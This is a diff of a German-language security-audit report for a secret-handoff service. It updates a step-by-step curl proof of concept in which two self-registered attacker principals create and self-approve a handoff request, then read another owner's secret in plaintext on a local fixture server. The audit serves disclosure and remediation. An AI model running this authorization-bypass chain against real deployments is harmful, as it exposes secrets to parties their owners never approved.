@@ -61,21 +61,30 @@ Dedup-Hinweise: T1 F-01 und T2 [HIGH] „Unauthentifizierte Principal-Registrier
 
 **Beschreibung:** Die Freigabe-Entscheidung prüft NICHT, ob der Entscheider der Owner/Inhaber der Resource ist. `resolve_approver()` akzeptiert JEDE authentifizierte Principal-ID; `approve_request` verbietet nur `actor == requester`. Da zudem jeder Anonyme Principals registrieren kann (H-01), kann ein Angreifer einen Grant-Request für ein fremdes Secret erstellen und ihn mit einem ZWEITEN Angreifer-Principal selbst genehmigen.
 
-**Reproduktion/PoC (vollständig durchgespielt; Fixture-Werte):**
+**Reproduktion/PoC (vollständig durchgespielt; Fixture-Werte; chain end-to-end verifiziert, T4):**
 ```bash
-# 1. Angreifer-Principal registrieren (anon, ohne Vorbesitz)
+# 0. Voraussetzung: Opfer hat ein Secret abgelegt → bekannter sref_…-Wert (Fixture)
+# 1. Angreifer-1 registrieren (anon, ohne Vorbesitz) — Schema PrincipalIn = {name, kind}
 curl -X POST http://127.0.0.1:8020/v1/principals -H 'Content-Type: application/json' \
-  -d '{"kind":"agent","display_name":"x","secret":"attacker-own"}'          # → ohp_…
-# 2. Grant-Request für fremdes Secret (bekannter sref) erstellen
-curl -X POST .../v1/grants -d '{"kind":"grant_request","requester_principal_id":"<attacker-agent>","secret_ref":"sref_…","scope":["read:FIXTURE_DEPLOY"]}'   # → hnd_…
-# 3. Zweiten Angreifer-Principal registrieren
-curl -X POST .../v1/principals -d '{"kind":"agent","display_name":"y","secret":"attacker-approver"}'   # → zweites ohp_…
-# 4. Grant SELBST genehmigen
-curl -X POST .../v1/handoffs/<hnd_…>/approve -d '{"principal_id":"<zweiter-attacker>"}'   # → 200 approved
-# 5. hs_-Code des Opfers pullen (als Requester) und redeemen → oh_-Token
+  -d '{"name":"attacker-one","kind":"agent"}'                       # → 200, ohp_…-Token (= Bearer A1)
+# 2. Handoff-Request für fremdes Secret erstellen — Endpoint ist /v1/handoffs (nicht /v1/grants)
+curl -X POST http://127.0.0.1:8020/v1/handoffs -H "Authorization: Bearer <ohp_A1>" \
+  -H 'Content-Type: application/json' \
+  -d '{"secret_ref":"sref_…","reason":"fixture-bypass"}'            # → 200, {"id":"<UUID>","state":"pending"}
+# 3. Zweiten Angreifer registrieren
+curl -X POST http://127.0.0.1:8020/v1/principals -H 'Content-Type: application/json' \
+  -d '{"name":"attacker-two","kind":"agent"}'                       # → 200, zweites ohp_…-Token (= Bearer A2)
+# 4. Request SELBST genehmigen — kein Body-Parameter; Auth = Bearer des zweiten Angreifers (oder ?sig=)
+curl -X POST http://127.0.0.1:8020/v1/handoffs/<handoff-id>/approve -H "Authorization: Bearer <ohp_A2>"
+                                                                    # → 200, {"code":"hs_…",…} (Einmalcode)
+# 5. hs_-Code des Opfers als Requester pullen und redeemen → oh_-Token
+curl -X GET http://127.0.0.1:8020/v1/handoffs/<handoff-id> -H "Authorization: Bearer <ohp_A1>"   # → hs_…-Code
+curl -X POST http://127.0.0.1:8020/v1/handoffs/redeem -H "Authorization: Bearer <ohp_A1>" \
+  -d '{"code":"hs_…"}'                                              # → 200, Scoped-Token oh_…
 # 6. GET /v1/secrets/<sref>/raw mit oh_-Token → 200, Klartext-Fixture-Wert
 ```
-Testergebnis: `VALUE EXTRACTED WITHOUT OWNER: True`.
+Hinweise: Handoff-IDs sind nackte UUIDs (kein `hnd_`-Präfix); `<handoff-id>` = `id` aus Schritt 2.
+Testergebnis: `VALUE EXTRACTED WITHOUT OWNER: True` (unabhängig nachgestellt in T4-Verifikation).
 
 **Auswirkung:** Kompletter Kompromiss des Kern-Versprechens („kein Agent sieht Secrets ohne Owner-Freigabe“) für jedes Secret, dessen `sref` bekannt ist. Leak-Pfade für `sref`: Audit-Log (H-04), Tunnel-Traffic (H-03), Referrer, geteilte Links. Damit ist die Deployment-Surface „open“ = Daten kompromittiert.
 
@@ -115,7 +124,7 @@ Testergebnis: `VALUE EXTRACTED WITHOUT OWNER: True`.
 **Reproduktion/PoC:**
 ```bash
 curl -X POST http://127.0.0.1:8020/v1/principals -H 'Content-Type: application/json' \
-  -d '{"kind":"agent","display_name":"x","secret":"attacker-own"}'   # → 201 mit ohp_-Token
+  -d '{"name":"x","kind":"agent"}'   # → 200 mit ohp_-Token
 ```
 Im Audit-Lauf: mehrere fremde Registrierungen ohne Vorbesitz; Audit-Flut pro Registrierung (Storage-DoS + Audit-Vergiftung).
 
@@ -358,7 +367,7 @@ python3 /opt/data/sec-audit/dbdump.py                              # DB-Inspekti
 .venv/bin/pip-audit                                                # Deps
 ```
 
-Beweis-Artefakte (nur Nicht-Secret-Identifikatoren und Fixture-Werte): `/opt/data/sec-audit/server.log` (Drop-Token-Leak + MultipleResultsFound-Traceback), `server-extra.log` (sig=-Leaks), DB-Backups `openhandoff.db.*.bak`, T2-Scripts `e2e_flow.py`/`attacker_poc.py`/`surface_audit.py`/`audit_inspect.py`.
+Beweis-Artefakte (nur Nicht-Secret-Identifikatoren und Fixture-Werte): `/opt/data/sec-audit/server.log` (Drop-Token-Leak + MultipleResultsFound-Traceback), `server-extra.log` (sig=-Leaks), DB-Backups `openhandoff.db.*.bak`, T2-Scripts `e2e_flow.py`/`surface_audit.py`/`audit_inspect.py` (ebenfalls unter `/opt/data/sec-audit/`).
 
 ---
 
